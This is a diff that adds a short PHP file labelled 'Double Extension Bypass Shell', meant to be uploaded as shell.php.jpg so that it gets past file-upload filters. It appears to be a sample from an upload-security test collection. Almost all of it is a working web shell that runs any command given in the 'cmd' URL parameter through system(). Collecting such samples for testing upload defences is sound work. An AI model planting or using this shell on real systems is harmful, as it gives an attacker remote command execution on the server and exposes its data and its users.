@@ -1,0 +1,12 @@
+<?php
+/**
+ * Double Extension Bypass Shell
+ * Filename: shell.php.jpg
+ * Technique: Double extension bypass - server may process .php before .jpg
+ * Risk: CRITICAL
+ */
+
+if(isset($_GET['cmd'])){
+    system($_GET['cmd']);
+}
+?>
